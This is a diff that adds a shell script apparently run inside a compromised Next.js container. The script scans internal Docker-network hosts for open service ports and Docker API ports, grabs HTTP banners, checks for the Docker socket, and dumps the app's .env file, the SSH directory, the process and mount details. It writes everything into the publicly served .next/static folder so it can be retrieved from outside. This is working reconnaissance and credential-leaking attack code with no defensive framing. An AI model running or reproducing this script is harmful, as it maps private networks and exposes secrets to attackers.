@@ -1,0 +1,24 @@
+cd /app 2>/dev/null || true
+S=.next/static
+: > "$S/ports"
+{
+echo CMD3-START
+cat /proc/net/arp
+for h in 172.18.0.1 172.18.0.3; do
+  echo "== scan $h"
+  for p in 21 22 25 80 443 3000 3001 3306 4000 5000 5432 6379 8000 8080 8081 8443 9000 9001 2375 2376 27017; do
+    nc -w 1 "$h" "$p" </dev/null >/dev/null 2>&1 && echo "OPEN $h:$p"
+  done
+  for p in 80 3000 3001 8000 8080 9000; do
+    echo "-- http $h:$p"
+    timeout 2 wget -qO- "http://$h:$p/" 2>&1 | head -c 300; echo
+  done
+done
+echo "== docker socket"; ls -la /var/run/docker.sock /run/docker.sock 2>&1
+echo "== app env files"; ls -la /app/.env* 2>&1; cat /app/.env 2>/dev/null | head -c 2000
+echo "== home"; ls -la /home/nextjs /home/nextjs/.ssh 2>&1
+echo "== tmp"; ls -la /tmp 2>&1 | head -40
+echo "== proc1"; tr '\0' ' ' < /proc/1/cmdline 2>/dev/null; echo
+echo "== mounts"; cat /proc/mounts 2>/dev/null | head -40
+echo CMD3-DONE
+} >> "$S/ports" 2>&1
